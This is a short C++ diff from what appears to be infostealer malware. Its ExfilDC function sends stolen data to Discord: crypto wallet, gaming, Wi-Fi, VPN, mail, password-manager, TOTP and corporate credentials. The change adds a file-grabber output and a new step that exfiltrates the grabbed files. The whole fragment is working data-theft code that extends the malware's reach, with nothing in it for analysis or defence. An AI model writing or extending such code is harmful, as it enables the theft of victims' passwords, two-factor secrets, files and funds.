@@ -130,7 +130,7 @@ void ExfilDC(const std::string& spark, const std::string& clip,
              const ExodusOut& exo, const GamingOut& gm,
              const WifiOut& wifi, const VpnOut& vpn,
              const MailOut& mail, const PassmanOut& pm,
-             const TotpOut& totp, const CorpOut& corp) {
+             const TotpOut& totp, const CorpOut& corp, const FileGrabOut& fg) {
     (void)shots;
     (void)host;
     if (DcSendEmbed("Spark Report", spark)) std::cout << "[dc] spark report sent\n";
@@ -174,6 +174,9 @@ void ExfilDC(const std::string& spark, const std::string& clip,
 
     if (DcSendEmbed("Corp", BuildCorpMsg(corp))) std::cout << "[dc] corp sent\n";
     else std::cout << "[dc] corp error\n";
+
+    if (DcSendEmbed("Files", BuildFileGrabMsg(fg))) std::cout << "[dc] files sent\n";
+    else std::cout << "[dc] files error\n";
 
     // Un solo zip final con todo (embed de resumen + adjunto)
     std::string emb = "{\"title\":\"Browsers\",\"description\":\""
